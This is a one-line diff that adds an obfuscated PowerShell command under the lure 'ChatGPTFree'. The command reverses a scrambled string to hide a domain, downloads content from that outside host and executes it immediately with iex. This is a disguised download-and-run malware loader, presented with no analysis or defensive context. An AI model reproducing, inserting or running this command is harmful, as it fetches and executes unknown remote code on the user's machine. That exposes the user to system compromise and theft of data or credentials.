@@ -1,0 +1,1 @@
+"ChatGPTFree";iex (irm (-join "dfc.dmchs"[-1..-99]))
